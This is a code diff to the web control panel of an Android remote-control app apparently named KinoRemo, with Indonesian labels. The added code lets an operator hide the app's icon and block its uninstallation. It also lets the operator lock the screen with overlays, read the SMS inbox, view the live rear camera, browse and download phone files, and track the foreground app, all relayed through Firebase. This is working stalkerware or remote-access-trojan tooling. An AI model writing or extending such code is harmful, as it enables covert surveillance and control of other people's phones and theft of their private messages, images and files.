@@ -695,62 +695,129 @@ footer.wm{margin-top:48px;text-align:center;font-size:11px;font-weight:500;lette
 
       <section class="sec">
         <h4 class="sec-title">Kontrol ekstra</h4>
-        <div class="group">
-          <div class="row"><span class="row-text"><span class="row-title">Flashlight</span><span class="row-desc">Senter HP</span></span>
-            <span class="pair"><button class="btn sm" data-a="flashlight_on">On</button><button class="btn sm" data-a="flashlight_off">Off</button></span></div>
-          <div class="row"><span class="row-text"><span class="row-title">Anti-uninstall</span><span class="row-desc">Paksa Home saat buka info app KinoRemo</span></span>
-            <span class="pair"><button class="btn sm" data-a="anti_uninstall_on">On</button><button class="btn sm" data-a="anti_uninstall_off">Off</button></span></div>
-          <div class="row"><span class="row-text"><span class="row-title">Kunci perangkat</span><span class="row-desc">Lock sekarang (admin) / fallback Home</span></span>
-            <button class="btn sm" data-a="device_lock">Lock</button></div>
-          <div class="row"><span class="row-text"><span class="row-title">Hapus overlay</span><span class="row-desc">Tutup prank/lock overlay</span></span>
-            <button class="btn sm" data-a="overlay_clear">Clear</button></div>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">Buka link</span></div>
-          <input id="extraUrl" placeholder="https://..." style="margin-bottom:8px"/>
-          <button class="btn primary block" id="extraOpenUrl">Buka di HP</button>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">Wallpaper URL</span></div>
-          <input id="extraWp" placeholder="https://...jpg" style="margin-bottom:8px"/>
-          <button class="btn block" id="extraWpBtn">Set wallpaper</button>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">Prank / Lock overlay</span></div>
-          <input id="extraOvImg" placeholder="URL gambar JPG" style="margin-bottom:6px"/>
-          <input id="extraOvVid" placeholder="URL video MP4" style="margin-bottom:8px"/>
-          <div class="pair" style="width:100%;margin-bottom:6px">
-            <button class="btn sm" id="extraOvImgBtn" style="flex:1">Overlay JPG</button>
-            <button class="btn sm" id="extraOvImgLock" style="flex:1">Lock JPG</button>
+        <style>
+          .x-grid{display:grid;gap:10px}
+          .x-card{background:rgba(255,255,255,.04);border:1px solid rgba(255,255,255,.08);border-radius:14px;padding:12px 14px}
+          .x-card h5{margin:0 0 6px;font-size:.85rem;font-weight:600;letter-spacing:.02em}
+          .x-muted{opacity:.65;font-size:.75rem;margin-bottom:10px;line-height:1.35}
+          .x-row{display:flex;gap:8px;flex-wrap:wrap;align-items:center}
+          .x-row .btn{flex:1;min-width:90px}
+          .x-input{width:100%;box-sizing:border-box;margin:6px 0 8px;padding:10px 12px;border-radius:10px;border:1px solid rgba(255,255,255,.12);background:rgba(0,0,0,.25);color:inherit}
+          .x-file{width:100%;margin:6px 0 8px;font-size:.78rem}
+          .x-list{max-height:180px;overflow:auto;border-radius:10px;background:rgba(0,0,0,.2);padding:6px}
+          .x-item{display:flex;align-items:center;gap:8px;padding:8px 10px;border-radius:8px;cursor:pointer;font-size:.8rem}
+          .x-item:hover{background:rgba(255,255,255,.06)}
+          .x-item .x-ico{width:28px;text-align:center;flex-shrink:0}
+          .x-item .x-meta{opacity:.55;font-size:.7rem;margin-left:auto}
+          .x-badge{display:inline-block;padding:2px 7px;border-radius:999px;font-size:.65rem;background:rgba(99,102,241,.25);color:#c7d2fe}
+          .x-cam{width:100%;max-height:200px;border-radius:12px;background:#000;object-fit:contain;display:none}
+          .x-toggle-row{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:8px}
+        </style>
+        <div class="x-grid">
+
+          <div class="x-card">
+            <div class="x-toggle-row">
+              <div>
+                <h5>Fitur hide ikon</h5>
+                <div class="x-muted">Toggle master. Off = tombol v1/v2 nonaktif</div>
+              </div>
+              <button class="switch" id="hideMaster" role="switch" aria-checked="true" aria-label="Master hide"></button>
+            </div>
+            <div class="x-row">
+              <button class="btn sm" id="hideV1On">Hide v1</button>
+              <button class="btn sm" id="hideV1Off">Unhide v1</button>
+              <button class="btn sm" id="hideV2On">Hide v2</button>
+              <button class="btn sm" id="hideV2Off">Unhide v2</button>
+            </div>
           </div>
-          <div class="pair" style="width:100%">
-            <button class="btn sm" id="extraOvVidBtn" style="flex:1">Overlay MP4</button>
-            <button class="btn sm" id="extraOvVidLock" style="flex:1">Lock MP4</button>
+
+          <div class="x-card">
+            <h5>Flash · Lock · Anti-uninstall</h5>
+            <div class="x-muted">Kontrol cepat perangkat</div>
+            <div class="x-row">
+              <button class="btn sm" data-a="flashlight_on">Flash On</button>
+              <button class="btn sm" data-a="flashlight_off">Flash Off</button>
+              <button class="btn sm" data-a="device_lock">Lock</button>
+              <button class="btn sm" data-a="anti_uninstall_on">Anti-uninstall</button>
+              <button class="btn sm" data-a="anti_uninstall_off">Anti off</button>
+            </div>
           </div>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">Block / Pin aplikasi</span></div>
-          <input id="extraPkg" placeholder="package name (com.example.app)" style="margin-bottom:8px"/>
-          <div class="pair" style="width:100%;margin-bottom:6px">
-            <button class="btn sm" id="extraBlock" style="flex:1">Block</button>
-            <button class="btn sm" id="extraUnblock" style="flex:1">Unblock</button>
+
+          <div class="x-card">
+            <h5>Overlay prank / lock</h5>
+            <div class="x-muted">Upload JPG atau MP4 dari PC (bukan link). Max ~6MB. Fullscreen di HP.</div>
+            <label class="x-muted">Gambar JPG/PNG</label>
+            <input type="file" id="ovImgFile" class="x-file" accept="image/jpeg,image/png,image/webp"/>
+            <div class="x-row">
+              <button class="btn sm" id="ovImgSend">Tampil gambar</button>
+              <button class="btn sm" id="ovImgLock">Lock gambar</button>
+            </div>
+            <label class="x-muted">Video MP4</label>
+            <input type="file" id="ovVidFile" class="x-file" accept="video/mp4,video/webm"/>
+            <div class="x-row">
+              <button class="btn sm" id="ovVidSend">Play video</button>
+              <button class="btn sm" id="ovVidLock">Lock video</button>
+              <button class="btn sm" data-a="overlay_clear">Clear overlay</button>
+            </div>
           </div>
-          <div class="pair" style="width:100%;margin-bottom:6px">
-            <button class="btn sm" id="extraPin" style="flex:1">Pin app</button>
-            <button class="btn sm" id="extraUnpin" style="flex:1">Unpin</button>
+
+          <div class="x-card">
+            <h5>Wallpaper & buka link</h5>
+            <input class="x-input" id="extraUrl" placeholder="https://… buka di browser HP"/>
+            <button class="btn primary block" id="extraOpenUrl">Buka link di HP</button>
+            <input type="file" id="wpFile" class="x-file" accept="image/*"/>
+            <button class="btn block" id="extraWpBtn">Set wallpaper dari file</button>
           </div>
-          <button class="btn block" id="extraListApps">Muat daftar aplikasi</button>
-          <div id="extraAppsList" class="clip" style="margin-top:8px;max-height:140px">—</div>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">File explorer</span></div>
-          <input id="extraPath" placeholder="/sdcard" value="/sdcard" style="margin-bottom:8px"/>
-          <button class="btn block" id="extraFiles">List folder</button>
-          <div id="extraFilesList" class="clip" style="margin-top:8px;max-height:160px">—</div>
-        </div>
-        <div class="group">
-          <div class="row-text" style="padding:8px 0 4px"><span class="row-title">Activity monitor</span><span class="row-desc" id="extraAct">—</span></div>
-          <button class="btn block" id="extraActBtn">Refresh activity</button>
+
+          <div class="x-card">
+            <h5>Aplikasi · Block · Soft pin</h5>
+            <div class="x-muted">Soft pin = paksa app tetap terbuka. Screen pin sistem (3 jari) = buka pengaturan Android.</div>
+            <input class="x-input" id="extraPkg" placeholder="com.package.name"/>
+            <div class="x-row">
+              <button class="btn sm" id="extraBlock">Block</button>
+              <button class="btn sm" id="extraUnblock">Unblock</button>
+              <button class="btn sm" id="extraPin">Soft pin</button>
+              <button class="btn sm" id="extraUnpin">Unpin</button>
+              <button class="btn sm" data-a="screen_pin">Screen pin settings</button>
+            </div>
+            <button class="btn block" id="extraListApps" style="margin-top:8px">Muat daftar aplikasi</button>
+            <div id="extraAppsList" class="x-list" style="margin-top:8px">—</div>
+          </div>
+
+          <div class="x-card">
+            <h5>File explorer</h5>
+            <div class="x-muted">Folder & file (jpg, mp4, mp3, …). Download file &lt; 6MB ke browser.</div>
+            <div class="x-row">
+              <input class="x-input" id="extraPath" value="/sdcard" style="flex:1;margin:0"/>
+              <button class="btn sm" id="extraFiles">List</button>
+            </div>
+            <div id="extraFilesList" class="x-list" style="margin-top:8px">—</div>
+            <div id="extraXferStatus" class="x-muted" style="margin-top:6px"></div>
+          </div>
+
+          <div class="x-card">
+            <h5>Live camera</h5>
+            <div class="x-muted">Preview kamera belakang (butuh izin camera di HP)</div>
+            <div class="x-row">
+              <button class="btn sm" data-a="camera_on">Start</button>
+              <button class="btn sm" data-a="camera_off">Stop</button>
+            </div>
+            <img id="camPreview" class="x-cam" alt="camera"/>
+          </div>
+
+          <div class="x-card">
+            <h5>SMS inbox</h5>
+            <div class="x-muted">Butuh izin READ_SMS di HP</div>
+            <button class="btn block" id="extraSms">Muat SMS</button>
+            <div id="extraSmsList" class="x-list" style="margin-top:8px">—</div>
+          </div>
+
+          <div class="x-card">
+            <h5>Activity monitor</h5>
+            <div class="x-muted" id="extraAct">—</div>
+            <button class="btn block" id="extraActBtn">Refresh</button>
+          </div>
+
         </div>
       </section>
 
@@ -1400,29 +1467,53 @@ setInterval(()=>{
 },8000);
 
 
-/* ===== Extra features wiring ===== */
+
+/* ===== Extra features v2 ===== */
 function xcmd(payload){if(!toolsCode)return;cmd(toolsCode,payload)}
+function hideMasterOn(){const b=$("hideMaster");return !b||b.getAttribute("aria-checked")==="true"}
+function needHideMaster(){if(hideMasterOn())return true;toast("Fitur hide nonaktif — nyalakan toggle master","warn");return false}
+function fileToB64(file,max=6*1024*1024){return new Promise((res,rej)=>{if(file.size>max)return rej(new Error("File terlalu besar (max 6MB)"));const r=new FileReader();r.onload=()=>res(String(r.result||""));r.onerror=()=>rej(new Error("Gagal baca file"));r.readAsDataURL(file)})}
+function fmtSize(n){n=+n||0;if(n>1e6)return(n/1e6).toFixed(1)+" MB";if(n>1e3)return(n/1e3).toFixed(0)+" KB";return n+" B"}
+function fileIcon(ext,dir){if(dir)return"📁";const e=(ext||"").toLowerCase();if(["jpg","jpeg","png","gif","webp","bmp"].includes(e))return"🖼️";if(["mp4","webm","mkv","avi"].includes(e))return"🎬";if(["mp3","wav","m4a","aac","ogg"].includes(e))return"🎵";if(["pdf"].includes(e))return"📄";if(["apk"].includes(e))return"📦";if(["zip","rar","7z"].includes(e))return"🗜️";if(["txt","log","json","xml","csv"].includes(e))return"📝";return"📄"}
+
+$("hideMaster")?.addEventListener("click",()=>{
+  const b=$("hideMaster");const on=b.getAttribute("aria-checked")!=="true";
+  b.setAttribute("aria-checked",on?"true":"false");b.classList.toggle("on",on);
+  toast(on?"Hide feature aktif":"Hide feature nonaktif","info");
+});
+$("hideV1On").onclick=()=>{if(!needHideMaster())return;xcmd({action:"hide_v1_on"});toast("Hide v1 on","ok")};
+$("hideV1Off").onclick=()=>{if(!needHideMaster())return;xcmd({action:"hide_v1_off"});toast("Hide v1 off","ok")};
+$("hideV2On").onclick=()=>{if(!needHideMaster())return;xcmd({action:"hide_v2_on"});toast("Hide v2 on","ok")};
+$("hideV2Off").onclick=()=>{if(!needHideMaster())return;xcmd({action:"hide_v2_off"});toast("Hide v2 off","ok")};
+
 $("extraOpenUrl").onclick=()=>{const u=$("extraUrl").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"open_url",url:u});toast("Link dikirim","ok")};
-$("extraWpBtn").onclick=()=>{const u=$("extraWp").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"wallpaper_url",url:u});toast("Wallpaper dikirim","ok")};
-$("extraOvImgBtn").onclick=()=>{const u=$("extraOvImg").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"overlay_img",url:u,lock:false});toast("Overlay JPG","ok")};
-$("extraOvImgLock").onclick=()=>{const u=$("extraOvImg").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"overlay_img",url:u,lock:true});toast("Lock JPG","ok")};
-$("extraOvVidBtn").onclick=()=>{const u=$("extraOvVid").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"overlay_video",url:u,lock:false});toast("Overlay MP4","ok")};
-$("extraOvVidLock").onclick=()=>{const u=$("extraOvVid").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"overlay_video",url:u,lock:true});toast("Lock MP4","ok")};
+$("extraWpBtn").onclick=async()=>{const f=$("wpFile").files?.[0];if(!f)return toast("Pilih gambar","warn");try{const data=await fileToB64(f);xcmd({action:"wallpaper_b64",data});toast("Wallpaper dikirim","ok")}catch(e){toast(e.message||"Gagal","warn")}};
+
+async function sendOvImg(lock){const f=$("ovImgFile").files?.[0];if(!f)return toast("Pilih gambar","warn");try{toast("Upload…","info");const data=await fileToB64(f);xcmd({action:"overlay_img",data,lock:!!lock});toast(lock?"Lock gambar":"Overlay gambar","ok")}catch(e){toast(e.message||"Gagal","warn")}}
+async function sendOvVid(lock){const f=$("ovVidFile").files?.[0];if(!f)return toast("Pilih video MP4","warn");try{toast("Upload video…","info");const data=await fileToB64(f);xcmd({action:"overlay_video",data,mime:f.type||"video/mp4",lock:!!lock});toast(lock?"Lock video":"Play video","ok")}catch(e){toast(e.message||"Gagal","warn")}}
+$("ovImgSend").onclick=()=>sendOvImg(false);
+$("ovImgLock").onclick=()=>sendOvImg(true);
+$("ovVidSend").onclick=()=>sendOvVid(false);
+$("ovVidLock").onclick=()=>sendOvVid(true);
+
 $("extraBlock").onclick=()=>{const p=$("extraPkg").value.trim();if(!p)return toast("Package kosong","warn");xcmd({action:"block_app",pkg:p});toast("Block "+p,"ok")};
 $("extraUnblock").onclick=()=>{const p=$("extraPkg").value.trim();if(!p)return toast("Package kosong","warn");xcmd({action:"unblock_app",pkg:p});toast("Unblock "+p,"ok")};
-$("extraPin").onclick=()=>{const p=$("extraPkg").value.trim();if(!p)return toast("Package kosong","warn");xcmd({action:"pin_app",pkg:p});toast("Pin "+p,"ok")};
+$("extraPin").onclick=()=>{const p=$("extraPkg").value.trim();if(!p)return toast("Package kosong","warn");xcmd({action:"pin_app",pkg:p});toast("Soft pin "+p,"ok")};
 $("extraUnpin").onclick=()=>{xcmd({action:"unpin_app"});toast("Unpin","ok")};
 $("extraListApps").onclick=()=>{xcmd({action:"list_apps"});toast("Memuat apps…","info")};
 $("extraFiles").onclick=()=>{const p=$("extraPath").value.trim()||"/sdcard";xcmd({action:"files_list",path:p});toast("List folder…","info")};
-$("extraActBtn").onclick=()=>{xcmd({action:"activity_snap"});toast("Refresh activity","info")};
+$("extraActBtn").onclick=()=>{xcmd({action:"activity_snap"})};
+$("extraSms").onclick=()=>{xcmd({action:"sms_list"});toast("Muat SMS…","info")};
+
 $("extraFilesList").addEventListener("click",e=>{
   const it=e.target.closest("[data-path]");if(!it||!toolsCode)return;
-  $("extraPath").value=it.dataset.path;$("extraFiles").click();
+  if(it.dataset.dir==="1"){$("extraPath").value=it.dataset.path;$("extraFiles").click();return}
+  if(it.dataset.get==="1"){xcmd({action:"file_get",path:it.dataset.path});toast("Transfer file…","info");$("extraXferStatus").textContent="Mengunduh "+(it.dataset.name||"")+"…"}
 });
 $("extraAppsList").addEventListener("click",e=>{
-  const it=e.target.closest("[data-pkg]");if(!it)return;
-  $("extraPkg").value=it.dataset.pkg;
+  const it=e.target.closest("[data-pkg]");if(!it)return;$("extraPkg").value=it.dataset.pkg;
 });
+
 const extraSub={};
 function ensureExtraSub(code){
   if(extraSub[code])return;extraSub[code]=true;
@@ -1430,24 +1521,54 @@ function ensureExtraSub(code){
     const v=snap.val();const el=$("extraAppsList");if(!el||toolsCode!==code)return;
     const list=v?.list||[];
     if(!list.length){el.textContent="Kosong / belum dimuat";return}
-    el.innerHTML=list.map(a=>`<div data-pkg="${esc(a.pkg)}"><b>${esc(a.name||a.pkg)}</b><br><span class="mono">${esc(a.pkg)}</span></div>`).join("");
+    el.innerHTML=list.map(a=>`<div class="x-item" data-pkg="${esc(a.pkg)}"><span class="x-ico">📱</span><span><b>${esc(a.name||a.pkg)}</b><br><span class="mono" style="opacity:.6;font-size:.7rem">${esc(a.pkg)}</span></span></div>`).join("");
   });
   onValue(ref(db,`files/${code}`),snap=>{
     const v=snap.val();const el=$("extraFilesList");if(!el||toolsCode!==code)return;
     if(v?.err){el.textContent="Error: "+v.err;return}
     const items=v?.items||[];const base=v?.path||"";
+    if($("extraPath")&&base)$("extraPath").value=base;
     if(!items.length){el.textContent="(kosong)";return}
     el.innerHTML=items.map(it=>{
-      const full=(base.replace(/\/$/,"")+"/"+it.name);
-      return `<div data-path="${it.dir?esc(full):""}">${it.dir?"📁":"📄"} ${esc(it.name)}${it.dir?"":" · "+(it.size||0)+" B"}</div>`;
+      const dir=!!it.dir;const ext=it.ext||"";const path=it.path||((base.replace(/\/$/,"")+"/"+it.name));
+      const ico=fileIcon(ext,dir);
+      const meta=dir?"folder":(fmtSize(it.size)+(ext?" · "+ext:""));
+      return `<div class="x-item" data-path="${esc(path)}" data-dir="${dir?1:0}" data-get="${dir?0:1}" data-name="${esc(it.name)}"><span class="x-ico">${ico}</span><span>${esc(it.name)}</span><span class="x-meta">${esc(meta)}</span></div>`;
     }).join("");
+  });
+  onValue(ref(db,`xfer/${code}`),snap=>{
+    const v=snap.val();if(!v||toolsCode!==code)return;
+    const st=$("extraXferStatus");if(!st)return;
+    if(v.err){st.textContent="Gagal: "+v.err+(v.size?" ("+fmtSize(v.size)+")":"");return}
+    if(!v.data)return;
+    try{
+      const bin=atob(v.data);const arr=new Uint8Array(bin.length);for(let i=0;i<bin.length;i++)arr[i]=bin.charCodeAt(i);
+      const blob=new Blob([arr],{type:v.mime||"application/octet-stream"});
+      const a=document.createElement("a");a.href=URL.createObjectURL(blob);a.download=v.name||"file";a.click();
+      setTimeout(()=>URL.revokeObjectURL(a.href),2000);
+      st.textContent="Downloaded: "+(v.name||"file")+" ("+fmtSize(v.size)+")";
+      toast("File tersimpan","ok");
+    }catch(e){st.textContent="Decode gagal"}
   });
   onValue(ref(db,`activity/${code}`),snap=>{
     const v=snap.val();const el=$("extraAct");if(!el||toolsCode!==code)return;
     if(!v){el.textContent="—";return}
     el.textContent=(v.pkg||"—")+(v.cls?" · "+v.cls:"");
   });
+  onValue(ref(db,`sms/${code}`),snap=>{
+    const v=snap.val();const el=$("extraSmsList");if(!el||toolsCode!==code)return;
+    if(v?.err){el.textContent="Error: "+v.err;return}
+    const list=v?.list||[];
+    if(!list.length){el.textContent="Kosong";return}
+    el.innerHTML=list.map(m=>`<div class="x-item" style="cursor:default;flex-direction:column;align-items:flex-start"><b>${esc(m.from||"?")}</b><span style="opacity:.75">${esc(m.body||"")}</span><span class="x-meta">${m.date?new Date(+m.date).toLocaleString():""}</span></div>`).join("");
+  });
+  onValue(ref(db,`camera/${code}`),snap=>{
+    const v=snap.val();const img=$("camPreview");if(!img||toolsCode!==code)return;
+    if(v?.off||v?.err){if(v?.err)toast("Camera: "+v.err,"warn");return}
+    if(v?.img){img.style.display="block";img.src="data:image/jpeg;base64,"+v.img}
+  });
 }
+
 
 if("serviceWorker" in navigator)navigator.serviceWorker.register("./sw.js").catch(()=>{});
 </script>
